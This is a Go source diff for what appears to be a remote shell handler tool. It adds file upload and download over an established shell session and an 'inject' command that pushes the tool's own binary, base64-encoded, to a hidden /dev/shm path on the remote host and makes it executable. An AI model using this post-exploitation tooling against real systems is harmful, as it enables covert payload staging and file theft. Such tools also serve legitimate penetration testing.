@@ -9,6 +9,7 @@ import (
 	"os"
 	"os/exec"
 	"os/signal"
+	"path/filepath"
 	"strings"
 	"syscall"
 	"time"
@@ -91,18 +92,25 @@ func attachConn(conn net.Conn, shellID int, execMode bool, outFile *os.File) {
 		}
 		if interactive {
 			interactive = false
-			interactivePrompt(s)
+			interactivePrompt(s, conn, execMode)
 			restoreRaw()
+			conn.SetReadDeadline(time.Time{})
 			syscall.SetNonblock(fd, true)
 		}
 		if execMode || s == nil {
-			if n, rerr := conn.Read(buf); n > 0 {
+			conn.SetReadDeadline(time.Now().Add(20 * time.Millisecond))
+			n, rerr := conn.Read(buf)
+			if n > 0 {
 				os.Stdout.Write(buf[:n])
 				if outFile != nil {
 					outFile.Write(buf[:n])
 				}
 			} else if rerr != nil {
-				break
+				if ne, ok := rerr.(net.Error); ok && ne.Timeout() {
+					// idle: loop back to poll stdin
+				} else {
+					break
+				}
 			}
 		} else {
 			emit()
@@ -135,7 +143,7 @@ func restoreRaw() {
 	set.Run()
 }
 
-func interactivePrompt(s *netShell) {
+func interactivePrompt(s *netShell, conn net.Conn, execMode bool) {
 	cooked := exec.Command("stty", "sane")
 	cooked.Stdin = os.Stdin
 	cooked.Run()
@@ -162,20 +170,76 @@ func interactivePrompt(s *netShell) {
 		case "help":
 			fmt.Println("commands: inject | upload <local> [remote] | download <remote> [local] | exit")
 		case "inject":
-			interactiveInject(s)
+			interactiveInject(s, conn, execMode)
 		case "upload":
-			interactiveUpload(parts[1:])
+			interactiveUpload(s, conn, execMode, parts[1:])
 		case "download":
-			interactiveDownload(parts[1:])
+			interactiveDownload(s, conn, execMode, parts[1:])
 		default:
 			warn("unknown command: %s (try: help)", parts[0])
 		}
 	}
 }
 
-func interactiveInject(s *netShell) {
+func remoteWrite(s *netShell, conn net.Conn, b string) error {
+	if s != nil {
+		s.mu.Lock()
+		_, err := s.conn.Write([]byte(b))
+		s.mu.Unlock()
+		return err
+	}
+	_, err := conn.Write([]byte(b))
+	return err
+}
+
+func normalize(b []byte) string {
+	return strings.ReplaceAll(strings.ReplaceAll(string(b), "\r\n", "\n"), "\r", "\n")
+}
+
+func randToken() string {
+	return fmt.Sprintf("%x", time.Now().UnixNano())
+}
+
+// waitMarker waits until token appears in the remote output and returns all
+// accumulated normalized output seen so far.
+func waitMarker(s *netShell, conn net.Conn, token string, timeout time.Duration) (string, bool) {
+	deadline := time.Now().Add(timeout)
+	needle := "\n" + token + "\n"
 	if s == nil {
-		warn("inject: no active session")
+		acc := make([]byte, 0, 4096)
+		buf := make([]byte, 32*1024)
+		for time.Now().Before(deadline) {
+			conn.SetReadDeadline(time.Now().Add(200 * time.Millisecond))
+			n, err := conn.Read(buf)
+			if n > 0 {
+				acc = append(acc, buf[:n]...)
+				if strings.Contains(normalize(acc), needle) {
+					return normalize(acc), true
+				}
+			}
+			if err != nil {
+				if ne, ok := err.(net.Error); ok && ne.Timeout() {
+					continue
+				}
+				return normalize(acc), strings.Contains(normalize(acc), needle)
+			}
+		}
+		return normalize(acc), strings.Contains(normalize(acc), needle)
+	}
+	for time.Now().Before(deadline) {
+		txt := normalize([]byte(s.buf.String()))
+		if strings.Contains(txt, needle) {
+			return txt, true
+		}
+		time.Sleep(50 * time.Millisecond)
+	}
+	txt := normalize([]byte(s.buf.String()))
+	return txt, strings.Contains(txt, needle)
+}
+
+func interactiveInject(s *netShell, conn net.Conn, execMode bool) {
+	if execMode {
+		warn("inject: not available for exec sessions")
 		return
 	}
 	exe, err := os.Executable()
@@ -190,43 +254,122 @@ func interactiveInject(s *netShell) {
 	}
 
 	b64 := base64.StdEncoding.EncodeToString(data)
-	const chunk = 2048
+	const chunk = 4096
 	remote := "/dev/shm/.e.cat"
+	token := randToken()
+	done := "DONE_" + token
 
-	s.mu.Lock()
-	defer s.mu.Unlock()
-	s.conn.Write([]byte("rm -f " + remote + ".b64 " + remote + "\n"))
-	for i := 0; i < len(b64); i += chunk {
-		end := i + chunk
-		if end > len(b64) {
-			end = len(b64)
+	go func() {
+		remoteWrite(s, conn, "rm -f "+remote+".b64 "+remote+"\n")
+		for i := 0; i < len(b64); i += chunk {
+			end := i + chunk
+			if end > len(b64) {
+				end = len(b64)
+			}
+			op := ">>"
+			if i == 0 {
+				op = ">"
+			}
+			remoteWrite(s, conn, "printf %s '"+b64[i:end]+"' "+op+" "+remote+".b64\n")
 		}
-		op := ">>"
-		if i == 0 {
-			op = ">"
-		}
-		s.conn.Write([]byte("printf %s '" + b64[i:end] + "' " + op + " " + remote + ".b64\n"))
+		remoteWrite(s, conn, "base64 -d "+remote+".b64 > "+remote+
+			" && chmod +x "+remote+" && rm -f "+remote+".b64 && echo "+done+"\n")
+	}()
+	if _, ok := waitMarker(s, conn, done, 120*time.Second); ok {
+		info("inject: e.cat loaded into RAM at %s", remote)
+	} else {
+		warn("inject: timed out waiting for remote")
 	}
-	s.conn.Write([]byte("base64 -d " + remote + ".b64 > " + remote +
-		" && chmod +x " + remote + " && rm -f " + remote + ".b64 && " +
-		remote + " --version\n"))
-	info("inject: e.cat loaded into RAM at %s", remote)
 }
 
-func interactiveUpload(args []string) {
+func interactiveUpload(s *netShell, conn net.Conn, execMode bool, args []string) {
+	if execMode {
+		warn("upload: not available for exec sessions")
+		return
+	}
 	if len(args) < 1 {
 		warn("usage: upload <local> [remote]")
 		return
 	}
-	warn("upload: not implemented yet")
+	local := args[0]
+	remote := "/tmp/" + filepath.Base(local)
+	if len(args) >= 2 {
+		remote = args[1]
+	}
+	data, err := os.ReadFile(local)
+	if err != nil {
+		errp("upload: %v", err)
+		return
+	}
+	b64 := base64.StdEncoding.EncodeToString(data)
+	token := randToken()
+	done := "DONE_" + token
+
+	go func() {
+		remoteWrite(s, conn, "base64 -d > '"+remote+"'\n")
+		const line = 120
+		for i := 0; i < len(b64); i += line {
+			end := i + line
+			if end > len(b64) {
+				end = len(b64)
+			}
+			remoteWrite(s, conn, b64[i:end]+"\n")
+		}
+		remoteWrite(s, conn, "\x04\n")
+		remoteWrite(s, conn, "echo "+done+"\n")
+	}()
+	if _, ok := waitMarker(s, conn, done, 120*time.Second); ok {
+		info("upload: %s -> %s (%d bytes)", local, remote, len(data))
+	} else {
+		warn("upload: timed out waiting for remote")
+	}
 }
 
-func interactiveDownload(args []string) {
+func interactiveDownload(s *netShell, conn net.Conn, execMode bool, args []string) {
+	if execMode {
+		warn("download: not available for exec sessions")
+		return
+	}
 	if len(args) < 1 {
 		warn("usage: download <remote> [local]")
 		return
 	}
-	warn("download: not implemented yet")
+	remote := args[0]
+	local := filepath.Base(remote)
+	if len(args) >= 2 {
+		local = args[1]
+	}
+	token := randToken()
+	start := "START_" + token
+	end := "END_" + token
+
+	if err := remoteWrite(s, conn, "echo "+start+"; base64 '"+remote+"'; echo "+end+"\n"); err != nil {
+		errp("download: %v", err)
+		return
+	}
+	txt, ok := waitMarker(s, conn, end, 120*time.Second)
+	if !ok {
+		warn("download: timed out waiting for remote")
+		return
+	}
+	si := strings.Index(txt, "\n"+start+"\n")
+	ei := strings.Index(txt, "\n"+end)
+	if si < 0 || ei < 0 || ei <= si {
+		warn("download: markers not found")
+		return
+	}
+	payload := txt[si+len(start)+2 : ei]
+	payload = strings.Join(strings.Fields(payload), "")
+	raw, err := base64.StdEncoding.DecodeString(payload)
+	if err != nil {
+		errp("download: decode: %v", err)
+		return
+	}
+	if err := os.WriteFile(local, raw, 0644); err != nil {
+		errp("download: %v", err)
+		return
+	}
+	info("download: %s -> %s (%d bytes)", remote, local, len(raw))
 }
 
 func cmdShellAttach(id int) {
